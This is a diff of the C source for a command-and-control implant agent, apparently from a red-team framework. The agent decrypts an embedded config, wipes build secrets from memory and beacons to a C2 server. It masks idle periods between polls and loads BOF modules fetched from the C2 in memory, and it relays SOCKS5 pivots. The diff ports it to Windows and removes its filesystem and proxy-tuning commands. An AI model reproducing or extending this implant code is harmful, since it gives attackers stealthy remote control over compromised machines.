@@ -5,10 +5,9 @@
  *   embedded config -> crypto backend -> selected transport -> session flow.
  * It checks in with the same host profile the Go agent reports
  * (agentutils.GatherSystemDetails, see sysinfo.c), brings up the message
- * tunnel, runs the filesystem/navigation commands the operator expects
- * (`ls`/`ls_dir` as CBOR []util.Dentry, `stat` as CBOR util.FileStat, `pwd`,
- * `cd`, `cat`) plus the in-memory file commands, and returns output like the
- * Go agent's NotifyC2. It reconnects with fresh check-ins when the C2 drops the
+ * tunnel, runs the in-memory file commands and module dispatch, and returns
+ * output like the Go agent's NotifyC2. Filesystem and identity commands are
+ * BOFs, not beacon commands. It reconnects with fresh check-ins when the C2 drops the
  * tunnel and masks the idle periods between poll windows. This is the binary
  * the e2e test drives against the real C2.
  *
@@ -48,20 +47,15 @@
 #include "memfile.h"
 #include "sysinfo.h"
 
-#include "cbor_util.h"
+#include "platform.h"
 
 #include "cbor.h"
 
-#include <dirent.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
-#include <sys/mman.h>
-#include <sys/stat.h>
-#include <sys/utsname.h>
 #include <time.h>
-#include <unistd.h>
 
 #ifdef C2_AGENT_TRACE
 #define TRACE(...)                                                             \
@@ -82,25 +76,6 @@ __attribute__((weak)) const size_t c2_embedded_config_len = 0;
 __attribute__((weak)) const uint8_t c2_magic_string[] = {0};
 __attribute__((weak)) const size_t c2_magic_string_len = 0;
 __attribute__((weak)) const char c2_build_version[] = "N/A";
-
-/* Drop a const build-time blob once its contents are no longer needed. The
- * page is briefly writable and immediately returned to read-only; this never
- * touches executable code. */
-static void wipe_rodata(const void *ptr, size_t len) {
-  if (ptr == NULL || len == 0)
-    return;
-  long page = sysconf(_SC_PAGESIZE);
-  if (page <= 0)
-    return;
-  uintptr_t addr = (uintptr_t)ptr;
-  uintptr_t start = addr & ~((uintptr_t)page - 1);
-  uintptr_t end = (addr + len + (uintptr_t)page - 1) & ~((uintptr_t)page - 1);
-  if (mprotect((void *)start, (size_t)(end - start), PROT_READ | PROT_WRITE) !=
-      0)
-    return;
-  memset((void *)ptr, 0, len);
-  (void)mprotect((void *)start, (size_t)(end - start), PROT_READ);
-}
 
 /* ------------------------------------------------------------------------- */
 /* Output buffer + builtin commands */
@@ -160,8 +135,7 @@ static void obuf_append(obuf *b, const char *s, size_t n) {
  */
 static void agent_sleep(const c2_agent_config *cfg, unsigned secs) {
   if (c2_bof_work_quiesce() != 0) {
-    struct timespec busy = {(time_t)secs, 0};
-    nanosleep(&busy, NULL);
+    c2_platform_sleep_ms(secs * 1000u);
     return;
   }
   /* The stager publishes the mask next to the agent. Use it whenever it is
@@ -172,8 +146,7 @@ static void agent_sleep(const c2_agent_config *cfg, unsigned secs) {
   /* No in-place masker: a supervising parent reclaims the process instead. */
   if (cfg->is_run_by_stager && c2_agent_identity_supervisor_present())
     exit(0);
-  struct timespec ts = {(time_t)secs, 0};
-  nanosleep(&ts, NULL);
+  c2_platform_sleep_ms(secs * 1000u);
 }
 
 /* The C agent masks the idle gap between poll windows. The default profile is
@@ -221,245 +194,6 @@ static int cmd_eq(c2_str a, const char *b) {
   if (a.len != bl)
     return 0;
   return memcmp(a.ptr, b, bl) == 0;
-}
-
-/* util.Dentry / util.FileStat CBOR keys, matching the Go structs the C2
- * decodes (controllers.ParseLSOutput / ParseStatOutput). */
-enum {
-  DENT_NAME = 1,
-  DENT_FTYPE = 2,
-  DENT_SIZE = 3,
-  DENT_DATE = 4,
-  DENT_OWNER = 5,
-  DENT_PERM = 6,
-};
-enum { FSTAT_NAME = 1, FSTAT_PERM = 2, FSTAT_CHECKSUM = 3, FSTAT_SIZE = 4 };
-
-static void mode_string(mode_t m, char out[11]) {
-  char type = '-';
-  if (S_ISDIR(m))
-    type = 'd';
-  else if (S_ISLNK(m))
-    type = 'L';
-  else if (S_ISCHR(m))
-    type = 'c';
-  else if (S_ISBLK(m))
-    type = 'b';
-  else if (S_ISFIFO(m))
-    type = 'p';
-  else if (S_ISSOCK(m))
-    type = 'S';
-  out[0] = type;
-  static const mode_t bits[9] = {0400, 0200, 0100, 0040, 0020,
-                                 0010, 0004, 0002, 0001};
-  static const char rwx[9] = {'r', 'w', 'x', 'r', 'w', 'x', 'r', 'w', 'x'};
-  for (int i = 0; i < 9; i++)
-    out[1 + i] = (m & bits[i]) ? rwx[i] : '-';
-  if (m & S_ISUID)
-    out[3] = (m & 0100) ? 's' : 'S';
-  if (m & S_ISGID)
-    out[6] = (m & 0010) ? 's' : 'S';
-  if (m & 01000)
-    out[9] = (m & 0001) ? 't' : 'T';
-  out[10] = '\0';
-}
-
-static void fmt_date(time_t t, char *out, size_t cap) {
-  struct tm tm;
-  if (localtime_r(&t, &tm) == NULL ||
-      strftime(out, cap, "%Y-%m-%d %H:%M:%S", &tm) == 0)
-    snprintf(out, cap, "N/A");
-}
-
-static int is_mem_path(const char *p) {
-  return strncmp(p, C2_MEMFILE_PREFIX, strlen(C2_MEMFILE_PREFIX)) == 0;
-}
-
-/* Append one util.Dentry map to an in-progress CBOR array. */
-static c2_status dentry_add(CborEncoder *arr, const char *name,
-                            const char *ftype, const char *size,
-                            const char *date, const char *perm) {
-  CborEncoder map;
-  c2_status st = c2_cbor_ec(cbor_encoder_create_map(arr, &map, 5));
-  if (st != C2_OK)
-    return st;
-  if ((st = c2_cbor_write_text(&map, DENT_NAME,
-                               c2_str_of(name, strlen(name)))) != C2_OK)
-    return st;
-  if ((st = c2_cbor_write_text(&map, DENT_FTYPE,
-                               c2_str_of(ftype, strlen(ftype)))) != C2_OK)
-    return st;
-  if ((st = c2_cbor_write_text(&map, DENT_SIZE,
-                               c2_str_of(size, strlen(size)))) != C2_OK)
-    return st;
-  if ((st = c2_cbor_write_text(&map, DENT_DATE,
-                               c2_str_of(date, strlen(date)))) != C2_OK)
-    return st;
-  if ((st = c2_cbor_write_text(&map, DENT_PERM,
-                               c2_str_of(perm, strlen(perm)))) != C2_OK)
-    return st;
-  return c2_cbor_ec(cbor_encoder_close_container(arr, &map));
-}
-
-/* `ls [--dst DIR] [DIR]`: CBOR []util.Dentry, exactly like the Go agent's
- * LsPath so the C2's controllers.ParseLSOutput can render it. */
-static void run_ls(const c2_memfile *mem, const char *dir, obuf *out) {
-  size_t cap = 1u << 20;
-  uint8_t *buf = (uint8_t *)malloc(cap);
-  if (buf == NULL) {
-    obuf_append(out, "ls failed\n", 10);
-    return;
-  }
-  CborEncoder enc;
-  cbor_encoder_init(&enc, buf, cap, 0);
-  CborEncoder arr;
-  c2_status st =
-      c2_cbor_ec(cbor_encoder_create_array(&enc, &arr, CborIndefiniteLength));
-
-  if (is_mem_path(dir)) {
-    size_t plen = strlen(dir);
-    int is_root = (plen == strlen(C2_MEMFILE_PREFIX));
-    for (size_t i = 0; st == C2_OK && mem != NULL && i < c2_memfile_count(mem);
-         i++) {
-      const char *k = c2_memfile_key_at(mem, i);
-      if (k == NULL || (!is_root && strncmp(k, dir, plen) != 0))
-        continue;
-      char sizebuf[48];
-      snprintf(sizebuf, sizeof(sizebuf), "%zu bytes",
-               c2_memfile_plain_len_at(mem, i));
-      st = dentry_add(&arr, k, "file (mem)", sizebuf, "N/A", "-rw-------");
-    }
-  } else {
-    struct stat sb;
-    if (stat(dir, &sb) == 0 && !S_ISDIR(sb.st_mode)) {
-      const char *base = strrchr(dir, '/');
-      base = base ? base + 1 : dir;
-      char sizebuf[48], date[64], perm[11];
-      snprintf(sizebuf, sizeof(sizebuf), "%lld bytes", (long long)sb.st_size);
-      fmt_date(sb.st_mtime, date, sizeof(date));
-      mode_string(sb.st_mode, perm);
-      st = dentry_add(&arr, base, "file", sizebuf, date, perm);
-    } else {
-      DIR *d = opendir(dir);
-      if (d == NULL) {
-        free(buf);
-        obuf_append(out, "cannot open directory\n", 22);
-        return;
-      }
-      struct dirent *e;
-      while (st == C2_OK && (e = readdir(d)) != NULL) {
-        char full[1024];
-        if (snprintf(full, sizeof(full), "%s/%s", dir, e->d_name) >=
-            (int)sizeof(full))
-          continue;
-        struct stat es;
-        if (stat(full, &es) != 0)
-          continue;
-        char sizebuf[48], date[64], perm[11];
-        snprintf(sizebuf, sizeof(sizebuf), "%lld bytes", (long long)es.st_size);
-        fmt_date(es.st_mtime, date, sizeof(date));
-        mode_string(es.st_mode, perm);
-        st = dentry_add(&arr, e->d_name, S_ISDIR(es.st_mode) ? "dir" : "file",
-                        sizebuf, date, perm);
-      }
-      closedir(d);
-    }
-  }
-
-  if (st == C2_OK)
-    st = c2_cbor_ec(cbor_encoder_close_container(&enc, &arr));
-  if (st == C2_OK)
-    obuf_append(out, (const char *)buf,
-                cbor_encoder_get_buffer_size(&enc, buf));
-  else
-    obuf_append(out, "ls failed\n", 10);
-  free(buf);
-}
-
-/* `stat [--dst|--path PATH]`: CBOR util.FileStat. */
-static void run_stat(const char *path, obuf *out) {
-  struct stat sb;
-  if (stat(path, &sb) != 0) {
-    obuf_append(out, "Error: cant stat file\n", 24);
-    return;
-  }
-  const char *base = strrchr(path, '/');
-  base = base ? base + 1 : path;
-  char perm[11];
-  mode_string(sb.st_mode, perm);
-
-  uint8_t buf[512];
-  CborEncoder enc, map;
-  cbor_encoder_init(&enc, buf, sizeof(buf), 0);
-  if (c2_cbor_ec(cbor_encoder_create_map(&enc, &map, 4)) != C2_OK) {
-    obuf_append(out, "stat failed\n", 12);
-    return;
-  }
-  c2_cbor_write_text(&map, FSTAT_NAME, c2_str_of(base, strlen(base)));
-  c2_cbor_write_text(&map, FSTAT_PERM, c2_str_of(perm, strlen(perm)));
-  c2_cbor_write_text(&map, FSTAT_CHECKSUM, c2_str_of("N/A", 3));
-  c2_cbor_write_int(&map, FSTAT_SIZE, (int64_t)sb.st_size);
-  if (c2_cbor_ec(cbor_encoder_close_container(&enc, &map)) != C2_OK) {
-    obuf_append(out, "stat failed\n", 12);
-    return;
-  }
-  obuf_append(out, (const char *)buf, cbor_encoder_get_buffer_size(&enc, buf));
-}
-
-static void run_cd(const char *path, obuf *out) {
-  if (path[0] == '\0' || chdir(path) != 0) {
-    obuf_append(out, "cd error\n", 9);
-    return;
-  }
-  char cwd[512];
-  if (getcwd(cwd, sizeof(cwd)) != NULL) {
-    obuf_append(out, cwd, strlen(cwd));
-    obuf_append(out, "\n", 1);
-  }
-}
-
-static void run_pwd(obuf *out) {
-  char cwd[512];
-  if (getcwd(cwd, sizeof(cwd)) != NULL) {
-    obuf_append(out, "current working directory: ", 27);
-    obuf_append(out, cwd, strlen(cwd));
-    obuf_append(out, "\n", 1);
-  }
-}
-
-static void run_mem_ls(const c2_memfile *mem, obuf *out) {
-  for (size_t i = 0; i < c2_memfile_count(mem); i++) {
-    const char *k = c2_memfile_key_at(mem, i);
-    obuf_append(out, k, strlen(k));
-    obuf_append(out, "\n", 1);
-  }
-}
-
-static void run_mem_read(c2_memfile *mem, const char *key, obuf *out) {
-  uint8_t *data = NULL;
-  size_t len = 0;
-  c2_status st =
-      c2_memfile_read_alloc(mem, c2_str_of(key, strlen(key)), &data, &len);
-  if (st != C2_OK) {
-    obuf_append(out, "read failed\n", 12);
-    return;
-  }
-  obuf_append(out, (const char *)data, len);
-  free(data);
-}
-
-/* `cat`: a memfs key is read through the cache, anything else off disk. */
-static void run_cat(const char *path, obuf *out) {
-  FILE *f = fopen(path, "rb");
-  if (f == NULL) {
-    obuf_append(out, "read failed\n", 12);
-    return;
-  }
-  char buf[4096];
-  size_t n;
-  while ((n = fread(buf, 1, sizeof(buf), f)) > 0)
-    obuf_append(out, buf, n);
-  fclose(f);
 }
 
 /* The single C2 -> agent delivery path.
@@ -520,25 +254,10 @@ static void run_download(c2_agent_session *s, c2_memfile *mem,
 }
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
-static const char *c2_arch_name(void) {
-  struct utsname un;
-  memset(&un, 0, sizeof(un));
-  if (uname(&un) != 0)
-    return "amd64";
-  if (strcmp(un.machine, "x86_64") == 0)
-    return "amd64";
-  if (strcmp(un.machine, "aarch64") == 0)
-    return "arm64";
-  if (strcmp(un.machine, "i686") == 0 || strcmp(un.machine, "i386") == 0)
-    return "386";
-  if (strcmp(un.machine, "riscv64") == 0)
-    return "riscv64";
-  return "amd64";
-}
-
-/* Memfs key of an in-memory dependency image: memfs:///<module>.so. */
+/* Memfs key of an in-memory dependency image: memfs:///<module>.<ext>. */
 static int dependency_key(const char *module, char *key, size_t cap) {
-  int n = snprintf(key, cap, "memfs:///%s.so", module);
+  int n =
+      snprintf(key, cap, "memfs:///%s.%s", module, c2_platform_module_ext());
   return (n < 0 || (size_t)n >= cap) ? -1 : n;
 }
 
@@ -562,10 +281,9 @@ static int dependency_matches(c2_agent_session *s, const uint8_t *data,
 /*
  * Ensure an in-memory dependency module is resident in memfs. A cached image is
  * reused only when it matches the SHA-256 the C2 supplied for this run; a stale
- * copy is replaced with one fresh <module>.<arch>.gz download. This is the
- * Linux analogue of the Windows COFFLoader DLL dependency and is shared by
- * every dependency the agent maps itself (the BOF loader and the RV32
- * interpreter).
+ * copy is replaced with one fresh <module>.<arch>.gz download. The loader
+ * dependency itself is platform-specific (coffloader_linux on Linux, the
+ * COFFLoader DLL on Windows); the cached image and digest logic are shared.
  */
 static c2_status ensure_dependency(c2_agent_session *s, c2_memfile *mem,
                                    const char *module, const char *checksum) {
@@ -585,7 +303,8 @@ static c2_status ensure_dependency(c2_agent_session *s, c2_memfile *mem,
   }
 
   char name[96];
-  int n = snprintf(name, sizeof(name), "%s.%s.gz", module, c2_arch_name());
+  int n =
+      snprintf(name, sizeof(name), "%s.%s.gz", module, c2_platform_goarch());
   if (n < 0 || (size_t)n >= sizeof(name))
     return C2_ERR_NOMEM;
 
@@ -614,20 +333,21 @@ static c2_status load_dependency(c2_memfile *mem, const char *module,
 #endif
 
 #if C2_AGENT_ENABLE_BOF
-/* Run one BOF object already in memory through the coffloader_linux
+/* Run one BOF object already in memory through the platform's loader
  * dependency. `tokens` are the packed-arg tokens c2_bof_pack_args consumes. */
 static void execute_bof(c2_agent_session *s, c2_memfile *mem,
                         const uint8_t *bof, size_t bof_len,
                         const char *export_name, const c2_str *tokens,
                         size_t tokenc, const char *dep_checksum, obuf *out) {
-  if (ensure_dependency(s, mem, "coffloader_linux", dep_checksum) != C2_OK) {
-    obuf_append(out, "bof: coffloader_linux unavailable\n", 34);
+  const char *dependency = c2_platform_bof_dependency();
+  if (ensure_dependency(s, mem, dependency, dep_checksum) != C2_OK) {
+    obuf_append(out, "bof: loader unavailable\n", 24);
     return;
   }
   uint8_t *loader = NULL;
   size_t loader_len = 0;
-  if (load_dependency(mem, "coffloader_linux", &loader, &loader_len) != C2_OK) {
-    obuf_append(out, "bof: coffloader_linux unavailable\n", 34);
+  if (load_dependency(mem, dependency, &loader, &loader_len) != C2_OK) {
+    obuf_append(out, "bof: loader unavailable\n", 24);
     return;
   }
 
@@ -637,77 +357,44 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
   uint8_t *packed = (uint8_t *)malloc(packed_cap);
   size_t packed_len = 0;
   char *result = NULL;
+  size_t result_len = 0;
   c2_status st = C2_OK;
   c2_bof_host_ctx host_ctx = {s, mem};
   c2_bof_host host = {&host_ctx,          c2_bof_host_read,
                       c2_bof_host_write,  c2_bof_host_upload,
-                      c2_bof_host_sha256, c2_bof_host_relay,
-                      c2_bof_host_exec};
+                      c2_bof_host_sha256, c2_bof_host_relay};
   if (packed == NULL) {
     st = C2_ERR_NOMEM;
   } else if (tokenc > 0) {
     st = c2_bof_pack_args(tokens, tokenc, packed, packed_cap, &packed_len);
   }
   if (st == C2_OK)
-    st =
-        c2_bof_run(loader, loader_len, bof, bof_len,
-                   (export_name != NULL && export_name[0]) ? export_name : "go",
-                   packed, packed_len, &host, &result);
+    st = c2_bof_run_len(loader, loader_len, bof, bof_len,
+                        (export_name != NULL && export_name[0]) ? export_name
+                                                                : "go",
+                        packed, packed_len, &host, &result, &result_len);
   if (st == C2_OK && result != NULL) {
-    obuf_append(out, result, strlen(result));
+    obuf_append(out, result, result_len);
     free(result);
   } else if (result != NULL) {
     obuf_append(out, "bof: ", 5);
-    obuf_append(out, result, strlen(result));
+    obuf_append(out, result, strnlen(result, result_len));
     obuf_append(out, "\n", 1);
     free(result);
   } else if (st != C2_OK) {
-    obuf_append(out, "bof: run failed\n", 16);
+    char msg[96];
+    int n = snprintf(msg, sizeof(msg), "bof: run failed st=%d\n", (int)st);
+    if (n > 0)
+      obuf_append(out, msg, (size_t)n);
   }
   free(packed);
   free(loader);
 }
 
-/* `bof <object> [export] [args...]`: run a Linux relocatable BOF through the
- * coffloader_linux dependency. Args are prefixed tokens (i/s/z/Z/b); when the
+/* `bof <object> [export] [args...]`: run a relocatable BOF through the
+ * platform loader dependency. Args are prefixed tokens (i/s/z/Z/b); when the
  * first optional token starts with such a prefix it is an argument and the
  * export defaults to "go". */
-static void run_bof(c2_agent_session *s, c2_memfile *mem,
-                    const c2_str_list *cmd, obuf *out) {
-  char object[512];
-  c2_cmd_argn(cmd, 1, object, sizeof(object));
-  if (!object[0]) {
-    obuf_append(out, "bof: missing object\n", 20);
-    return;
-  }
-
-  char export_name[64] = "go";
-  size_t arg_start = 2;
-  if (cmd->count > 2 && cmd->items[2].len > 0) {
-    char c0 = cmd->items[2].ptr[0];
-    if (c0 != 'i' && c0 != 's' && c0 != 'z' && c0 != 'Z' && c0 != 'b') {
-      size_t n = cmd->items[2].len;
-      if (n >= sizeof(export_name))
-        n = sizeof(export_name) - 1;
-      memcpy(export_name, cmd->items[2].ptr, n);
-      export_name[n] = '\0';
-      arg_start = 3;
-    }
-  }
-
-  char key[512];
-  size_t key_len = c2_memfile_key(object, strlen(object), key, sizeof(key));
-  uint8_t *bof = NULL;
-  size_t bof_len = 0;
-  if (key_len == 0 || c2_memfile_read_alloc(mem, c2_str_of(key, key_len), &bof,
-                                            &bof_len) != C2_OK) {
-    obuf_append(out, "bof: object not found\n", 22);
-    return;
-  }
-  execute_bof(s, mem, bof, bof_len, export_name, &cmd->items[arg_start],
-              cmd->count - arg_start, NULL, out);
-  free(bof);
-}
 
 #endif /* C2_AGENT_ENABLE_BOF */
 
@@ -733,8 +420,7 @@ static void execute_rv(c2_agent_session *s, c2_memfile *mem,
   c2_bof_host_ctx host_ctx = {s, mem};
   c2_bof_host host = {&host_ctx,          c2_bof_host_read,
                       c2_bof_host_write,  c2_bof_host_upload,
-                      c2_bof_host_sha256, c2_bof_host_relay,
-                      c2_bof_host_exec};
+                      c2_bof_host_sha256, c2_bof_host_relay};
   c2_status st = c2_rv_run(loader, loader_len, image, image_len, bof_args,
                            bof_len, &host, &result);
   if (st == C2_OK && result != NULL) {
@@ -752,69 +438,8 @@ static void execute_rv(c2_agent_session *s, c2_memfile *mem,
 }
 #endif /* C2_AGENT_ENABLE_RVVM */
 
-/* The poll loop's configuration. `!proxy_tune` adjusts it at runtime while a
- * SOCKS5 pivot is bound; the loop re-reads interval and window every cycle. */
-static c2_agent_config *g_poll_cfg;
-/* Set by `!proxy_tune`: the C2 learns the new poll profile (and its derived
- * removal deadline) only from a check-in. */
+/* Set when the C2 must learn a changed poll profile from a check-in. */
 static int *g_need_checkin;
-static int32_t g_pivot_saved_interval;
-static int32_t g_pivot_saved_window;
-static int g_pivot_tuned;
-
-/* `!proxy_tune --mode on --interval N --window M` / `--mode off`: a SOCKS5 pivot
- * needs the agent to pick commands up quickly, so the C2 asks it to poll more
- * often and hold its message window open longer while the pivot lives. This
- * costs stealth: the agent stays unmasked and beacons far more often. The
- * agent saves its own profile once and restores it on --mode off, so a stopped
- * pivot leaves the configured beacon timing untouched. */
-static void run_proxy_tune(const c2_str_list *cmd, obuf *out) {
-  if (g_poll_cfg == NULL) {
-    obuf_append(out, "proxy_tune: no poll profile\n", 29);
-    return;
-  }
-  char mode[16] = "";
-  c2_cmd_pick_flag(cmd, "--mode", mode, sizeof(mode));
-  if (strcmp(mode, "off") == 0) {
-    if (g_pivot_tuned) {
-      g_poll_cfg->poll_interval = g_pivot_saved_interval;
-      g_poll_cfg->poll_window = g_pivot_saved_window;
-      g_pivot_tuned = 0;
-      if (g_need_checkin != NULL)
-        *g_need_checkin = 1;
-    }
-    obuf_append(
-        out, "proxy_tune: restored the configured interval and window\n", 53);
-    return;
-  }
-  if (strcmp(mode, "on") != 0) {
-    obuf_append(out, "proxy_tune: --mode must be on or off\n", 37);
-    return;
-  }
-  if (!g_pivot_tuned) {
-    g_pivot_saved_interval = g_poll_cfg->poll_interval;
-    g_pivot_saved_window = g_poll_cfg->poll_window;
-    g_pivot_tuned = 1;
-  }
-  char value[16] = "";
-  c2_cmd_pick_flag(cmd, "--interval", value, sizeof(value));
-  int interval = atoi(value);
-  if (interval > 0 && interval <= 3600)
-    g_poll_cfg->poll_interval = (int32_t)interval;
-  value[0] = '\0';
-  c2_cmd_pick_flag(cmd, "--window", value, sizeof(value));
-  int window = atoi(value);
-  if (window > 0 && window <= 3600)
-    g_poll_cfg->poll_window = (int32_t)window;
-  if (g_need_checkin != NULL)
-    *g_need_checkin = 1;
-  char msg[96];
-  int n =
-      snprintf(msg, sizeof(msg), "proxy_tune: interval=%d window=%d\n",
-               (int)g_poll_cfg->poll_interval, (int)g_poll_cfg->poll_window);
-  if (n > 0)
-    obuf_append(out, msg, (size_t)n);
-}
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
 /* `!proxy_start --token <t> --target <host:port>`: the C2's SOCKS5 listener
@@ -857,12 +482,8 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   args[0] = c2_str_of(token_arg, (size_t)n);
   args[1] = c2_str_of(target_arg, (size_t)m);
 
-#if defined(__x86_64__)
-#if C2_AGENT_ENABLE_BOF
+#if C2_AGENT_ENABLE_BOF && (C2_PLATFORM_WINDOWS || defined(__x86_64__))
   execute_bof(s, mem, bof, bof_len, "go", args, 2, NULL, out);
-#else
-  obuf_append(out, "proxy_start: built without BOF support\n", 39);
-#endif
 #elif C2_AGENT_ENABLE_RVVM
   size_t packed_cap = 4;
   for (size_t i = 0; i < 2; i++)
@@ -1055,69 +676,14 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
     name.len--;
   }
 
-  char arg[512], arg2[512];
-  c2_cmd_argn(&m->cmd_slice, 1, arg, sizeof(arg));
-  c2_cmd_argn(&m->cmd_slice, 2, arg2, sizeof(arg2));
-
-  if (cmd_eq(name, "ls") || cmd_eq(name, "ls_dir")) {
-    c2_cmd_pick_path(&m->cmd_slice, 1, ".", arg, sizeof(arg));
-    run_ls(mem, arg, out);
-  } else if (cmd_eq(name, "pwd")) {
-    run_pwd(out);
-  } else if (cmd_eq(name, "cd")) {
-    c2_cmd_pick_path(&m->cmd_slice, 1, NULL, arg, sizeof(arg));
-    run_cd(arg, out);
-  } else if (cmd_eq(name, "stat")) {
-    c2_cmd_pick_path(&m->cmd_slice, 1, ".", arg, sizeof(arg));
-    run_stat(arg, out);
-  } else if (cmd_eq(name, "whoami")) {
-    const char *u = getenv("USER");
-    if (u != NULL) {
-      obuf_append(out, u, strlen(u));
-      obuf_append(out, "\n", 1);
-    }
-  } else if (cmd_eq(name, "mem_write")) {
-    char key[512];
-    size_t kl = c2_memfile_key(arg, strlen(arg), key, sizeof(key));
-    if (kl == 0) {
-      obuf_append(out, "invalid key\n", 12);
-    } else {
-      c2_status st = c2_memfile_write(mem, c2_str_of(key, kl),
-                                      (const uint8_t *)arg2, strlen(arg2));
-      if (st == C2_OK)
-        obuf_append(out, "ok\n", 3);
-      else
-        obuf_append(out, "write failed\n", 13);
-    }
-  } else if (cmd_eq(name, "mem_read")) {
-    char key[512];
-    size_t kl = c2_memfile_key(arg, strlen(arg), key, sizeof(key));
-    if (kl == 0)
-      obuf_append(out, "invalid key\n", 12);
-    else
-      run_mem_read(mem, key, out);
-  } else if (cmd_eq(name, "cat")) {
-    c2_cmd_pick_path(&m->cmd_slice, 1, NULL, arg, sizeof(arg));
-    if (is_mem_path(arg))
-      run_mem_read(mem, arg, out);
-    else
-      run_cat(arg, out);
-  } else if (cmd_eq(name, "mem_ls")) {
-    run_mem_ls(mem, out);
-  } else if (cmd_eq(name, "download") || cmd_eq(name, "put")) {
+  if (cmd_eq(name, "download") || cmd_eq(name, "put")) {
     /* An operator upload is the module-payload fetch with a destination. */
     run_download(s, mem, &m->cmd_slice, out);
-  } else if (cmd_eq(name, "proxy_tune")) {
-    run_proxy_tune(&m->cmd_slice, out);
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
   } else if (cmd_eq(name, "proxy_start")) {
     run_proxy_start(s, mem, &m->cmd_slice, out);
   } else if (cmd_eq(name, "custom_module")) {
     run_custom_module(s, mem, &m->cmd_slice, out);
-#endif
-#if C2_AGENT_ENABLE_BOF
-  } else if (cmd_eq(name, "bof")) {
-    run_bof(s, mem, &m->cmd_slice, out);
 #endif
   } else {
     obuf_append(out, "unsupported command\n", 20);
@@ -1150,7 +716,7 @@ __attribute__((visibility("default"))) int main(void) {
     return 1;
   }
   TRACE("[agent] config decrypted: %zu bytes\n", plain_len);
-  wipe_rodata(c2_embedded_config, c2_embedded_config_len);
+  c2_platform_wipe_rodata((void *)c2_embedded_config, c2_embedded_config_len);
 
   c2_agent_config cfg;
   memset(&cfg, 0, sizeof(cfg));
@@ -1165,8 +731,6 @@ __attribute__((visibility("default"))) int main(void) {
     return 1;
   }
   cfg.magic_string = magic;
-  /* !proxy_tune adjusts this same storage while a SOCKS5 pivot is bound. */
-  g_poll_cfg = &cfg;
   /* The stager maps a mask entry point beside the agent; probe it
    * unconditionally. Non-stager launches fail validation and keep normal
    * sleep behavior. */
@@ -1202,7 +766,7 @@ __attribute__((visibility("default"))) int main(void) {
   c2_secure_zero(restored_pub, sizeof(restored_pub));
   /* The PSK is derived in c2_session_init; the build secret is not needed
    * after this point. */
-  wipe_rodata(c2_magic_string, c2_magic_string_len);
+  c2_platform_wipe_rodata((void *)c2_magic_string, c2_magic_string_len);
   cfg.magic_string = c2_str_of(NULL, 0);
   TRACE("[agent] session init ok\n");
 
